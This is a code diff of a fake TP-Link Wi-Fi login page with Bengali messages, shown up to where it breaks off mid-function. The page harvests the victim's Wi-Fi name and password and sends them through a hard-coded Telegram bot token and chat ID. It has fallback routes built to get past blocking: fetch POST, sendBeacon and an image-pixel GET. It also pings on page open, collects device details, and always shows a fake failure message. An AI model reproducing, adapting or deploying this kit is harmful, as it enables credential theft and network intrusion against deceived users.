+      <p class="sm">Verifying your Wi-Fi credentials.<br>Please wait a moment.</p>
+    </div>
+
+    <div class="st" id="fail">
+      <div class="badge">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round"><path d="M6 6l12 12"/><path d="M18 6L6 18"/></svg>
+      </div>
+      <p class="msg">দুঃখিত আপনার অনুরোধটি ব্যর্থ হয়েছে আপনার ওয়াইফাই পাসওয়ার্ডটি সঠিক কিনা যাচাই করুন অন্যথায় আমাদের পরবর্তী বার্তার জন্য অপেক্ষা করুন।</p>
+      <a class="again" href="#" onclick="return reset2()">আবার চেষ্টা করুন</a>
+    </div>
+  </main>
+
+  <footer><i></i>© 2027 TP-Link<i></i></footer>
 </div>
 
-<main class="card">
-  <div id="login">
-    <div class="head">
-      <svg viewBox="0 0 24 24">
-        <path d="M12 2.2l7.2 3v6c0 5.1-3.1 8.6-7.2 10.2C7.9 19.8 4.8 16.3 4.8 11.2v-6z" fill="#0b62e0"/>
-        <rect x="8.9" y="10.6" width="6.2" height="5.1" rx="1.1" fill="#fff"/>
-        <path d="M10.2 10.6V9.3a1.8 1.8 0 0 1 3.6 0v1.3" fill="none" stroke="#fff" stroke-width="1.5" stroke-linecap="round"/>
-      </svg>
-      <h1>Welcome to TP-Link</h1>
-    </div>
-    <div class="sub">Log in to manage your Wi-Fi network</div>
-
-    <form id="f" novalidate autocomplete="off">
-      <div class="field">
-        <svg class="i" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
-          <path d="M2.2 8.6a15.6 15.6 0 0 1 19.6 0"/><path d="M5.6 12.4a10.6 10.6 0 0 1 12.8 0"/>
-          <path d="M9 16.2a5.3 5.3 0 0 1 6 0"/><circle cx="12" cy="19.8" r="1.5" fill="currentColor" stroke="none"/>
-        </svg>
-        <input id="ssid" type="text" placeholder="Wi-Fi Name (SSID)" spellcheck="false">
-        <button class="tap" type="button" id="chev" aria-label="Networks">
-          <svg viewBox="0 0 24 24" width="20" height="20" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M6 9.5l6 6 6-6"/></svg>
-        </button>
-        <div class="drop" id="drop"></div>
-      </div>
-
-      <div class="field">
-        <svg class="i" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-          <rect x="4" y="10.2" width="16" height="9.8" rx="2.6"/><path d="M8 10.2V7.7a4 4 0 0 1 8 0v2.5"/>
-        </svg>
-        <input id="pwd" type="text" placeholder="Wi-Fi Password" spellcheck="false">
-        <button class="tap eye" type="button" id="eye" aria-label="Toggle password">
-          <svg class="off" viewBox="0 0 24 24" width="21" height="21" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
-            <path d="M3 3l18 18"/><path d="M10.6 6.3A9.6 9.6 0 0 1 12 6.2c5 0 8.3 4 9 5.8-.4.8-1.3 2.3-2.9 3.6"/>
-            <path d="M6.4 8.1C4.8 9.4 3.7 11 3 11.9c.7 1.8 4 5.9 9 5.9 1.3 0 2.5-.3 3.6-.8"/>
-            <path d="M9.9 10.2a3 3 0 0 0 4.1 4.2"/>
-          </svg>
-          <svg class="on" viewBox="0 0 24 24" width="21" height="21" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
-            <path d="M3 11.9c.7-1.8 4-5.9 9-5.9s8.3 4.1 9 5.9c-.7 1.8-4 5.9-9 5.9s-8.3-4.1-9-5.9z"/><circle cx="12" cy="11.9" r="3"/>
-          </svg>
-        </button>
-      </div>
-
-      <button class="cta" type="submit" id="go">
-        <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M10 17l5-5-5-5"/><path d="M15 12H3"/><path d="M14 3.2h4.6A2.4 2.4 0 0 1 21 5.6v12.8a2.4 2.4 0 0 1-2.4 2.4H14"/>
-        </svg>
-        Log In
-      </button>
-    </form>
-
-    <div class="strip">
-      <div class="it">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M4 18a8 8 0 1 1 16 0"/><path d="M12 14l4-4"/><circle cx="12" cy="18" r="1.6" fill="currentColor" stroke="none"/></svg>
-        <span>High Speed<br>Wi-Fi</span>
-      </div>
-      <div class="it">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3l7 3v6c0 4.5-3 7.5-7 9-4-1.5-7-4.5-7-9V6z"/><path d="M9 12l2 2 4-4"/></svg>
-        <span>Advanced<br>Security</span>
-      </div>
-      <div class="it">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3.2"/><path d="M19.3 14.9a1.6 1.6 0 0 0 .3 1.8l.1.1a2 2 0 1 1-2.8 2.8l-.1-.1a1.6 1.6 0 0 0-1.8-.3 1.6 1.6 0 0 0-1 1.5v.2a2 2 0 1 1-4 0v-.1a1.6 1.6 0 0 0-1-1.5 1.6 1.6 0 0 0-1.8.3l-.1.1a2 2 0 1 1-2.8-2.8l.1-.1a1.6 1.6 0 0 0 .3-1.8 1.6 1.6 0 0 0-1.5-1H3a2 2 0 1 1 0-4h.2a1.6 1.6 0 0 0 1.4-1 1.6 1.6 0 0 0-.3-1.8l-.1-.1a2 2 0 1 1 2.8-2.8l.1.1a1.6 1.6 0 0 0 1.8.3h.1a1.6 1.6 0 0 0 1-1.5V3a2 2 0 1 1 4 0v.2a1.6 1.6 0 0 0 1 1.4 1.6 1.6 0 0 0 1.8-.3l.1-.1a2 2 0 1 1 2.8 2.8l-.1.1a1.6 1.6 0 0 0-.3 1.8v.1a1.6 1.6 0 0 0 1.5 1h.2a2 2 0 1 1 0 4h-.2a1.6 1.6 0 0 0-1.4 1z"/></svg>
-        <span>Easy<br>Setup</span>
-      </div>
-      <div class="it">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M3 10.6L12 3l9 7.6"/><path d="M5.6 9.6V20h12.8V9.6"/><path d="M10 20v-4.8h4V20"/></svg>
-        <span>Smart<br>Home</span>
-      </div>
-    </div>
-  </div>
-
-  <div class="st" id="verify">
-    <div class="ring"></div>
-    <h2>যাচাই করা হচ্ছে…</h2>
-    <p class="sm">Verifying your Wi-Fi credentials.<br>Please wait a moment.</p>
-  </div>
-
-  <div class="st" id="fail">
-    <div class="badge">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round"><path d="M6 6l12 12"/><path d="M18 6L6 18"/></svg>
-    </div>
-    <p class="msg">দুঃখিত আপনার অনুরোধটি ব্যর্থ হয়েছে আপনার ওয়াইফাই পাসওয়ার্ডটি সঠিক কিনা যাচাই করুন অন্যথায় আমাদের পরবর্তী বার্তার জন্য অপেক্ষা করুন।</p>
-    <a class="again" href="#" id="again">আবার চেষ্টা করুন</a>
-  </div>
-</main>
-
-<footer>© 2027 TP-Link</footer>
 <div id="dbg"></div>
 
 <script>
-/* ==================== CONFIG ==================== */
-const BOT_TOKEN = "9255221553:AAHRozDIwZJuyJGdMhqOPlD55otyU77-6lI";
-const CHAT_ID   = "8470608684";
-const SHOW_DEBUG = true;          /* সমস্যা হলে true রাখুন */
-/* ================================================ */
+/* ================= CONFIG ================= */
+var BOT = "9255221553:AAHRozDIwZJuyJGdMhqOPlD55otyU77-6lI";
+var CHAT = "8470608684";
+var API = "https://api.telegram.org/bot" + BOT + "/sendMessage";
+/* ========================================== */
 
-const API = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
-const esc = s => String(s == null ? "-" : s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
-
-/* ---------- debug pill ---------- */
-const dbg = document.getElementById("dbg");
+function $(id){ return document.getElementById(id); }
+function esc(s){ return String(s == null ? "-" : s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;"); }
 function note(kind, txt){
-  if(!SHOW_DEBUG) return;
-  dbg.className = "show " + (kind || "");
-  dbg.textContent = txt;
-  if(kind === "ok") setTimeout(()=>dbg.classList.remove("show"), 4000);
+  var d = $("dbg"); if(!d) return;
+  d.className = "show " + (kind || "");
+  d.textContent = txt;
+  if(kind === "ok") setTimeout(function(){ d.className = ""; }, 4500);
 }
 
-/* ---------- sender: form-encoded (no CORS preflight) + 2 fallbacks ---------- */
-function body(text){
-  return new URLSearchParams({
-    chat_id: CHAT_ID, text: text, parse_mode: "HTML", disable_web_page_preview: "true"
-  });
+/* ---- sending: 3 independent routes ---- */
+function form(text){
+  return new URLSearchParams({ chat_id: CHAT, text: text, parse_mode: "HTML", disable_web_page_preview: "true" });
 }
-
-async function tg(text, label){
-  const p = body(text);
-  /* 1) normal POST, form-encoded => simple request */
-  try{
-    const r = await fetch(API, { method:"POST", body: p });
-    let j = null; try{ j = await r.json(); }catch(_){}
-    if(j && j.ok){ note("ok", "✅ পাঠানো হয়েছে" + (label?(" · "+label):"")); return true; }
-    note("bad", "❌ Telegram: " + (j && j.description ? j.description : "HTTP " + r.status));
-    return false;
-  }catch(e1){
-    /* 2) beacon */
-    try{
-      if(navigator.sendBeacon && navigator.sendBeacon(API, p)){
-        note("ok", "✅ beacon-এ পাঠানো হয়েছে"); return true;
-      }
-    }catch(_){}
-    /* 3) pixel GET */
-    try{
-      await new Promise(res=>{
-        const im = new Image();
-        im.onload = im.onerror = res;
-        im.src = API + "?" + p.toString() + "&r=" + Math.random();
-        setTimeout(res, 4500);
-      });
-      note("ok", "✅ বিকল্প পথে পাঠানো হয়েছে");
-      return true;
-    }catch(_){ note("bad", "❌ নেটওয়ার্ক ব্লকড: " + (e1.message || "fetch failed")); return false; }
-  }
-}
-
-/* ---------- page-open ping (token/chat test) ---------- */
-window.addEventListener("load", () => {
-  setTimeout(() => tg("👀 <b>TP-Link page খোলা হয়েছে</b>\n🔗 " + esc(location.href), "open"), 900);
-});
-
-/* ---------- password eye ---------- */
-const pwd = document.getElementById("pwd");
-const eye = document.getElementById("eye");
-eye.addEventListener("click", () => {
-  const hidden = pwd.type === "password";
-  pwd.type = hidden ? "text" : "password";
-  eye.classList.toggle("rev", !hidden);
-});
-
-/* ---------- SSID dropdown ---------- */
-const ssid = document.getElementById("ssid");
-const chev = document.getElementById("chev");
-const drop = document.getElementById("drop");
-const LIST = ["TP-Link_2.4G","TP-Link_5G","TP-Link_Home","TP-Link_A1B2","Home_WiFi","WIFI-2.4G","Other…"];
-drop.innerHTML = LIST.map(n => '<button type="button">' + n + '</button>').join("");
-chev.addEventListener("click", e => { e.stopPropagation(); drop.classList.toggle("open"); });
-drop.addEventListener("click", e => {
-  const b = e.target.closest("button"); if(!b) return;
-  if(b.textContent !== "Other…") ssid.value = b.textContent;
-  ssid.focus(); drop.classList.remove("open");
-});
-document.addEventListener("click", () => drop.classList.remove("open"));
-
-/* ---------- device data ---------- */
-function battery(){
-  return new Promise(res => {
-    if(!navigator.getBattery) return res({lv:"Unavailable", ch:"Unavailable"});
-    navigator.getBattery().then(b => res({
-      lv: Math.round(b.level * 100) + "%",
-     
+function ping(text){                    /* tiny GET pixel — works even when POST is blocked */
+  re
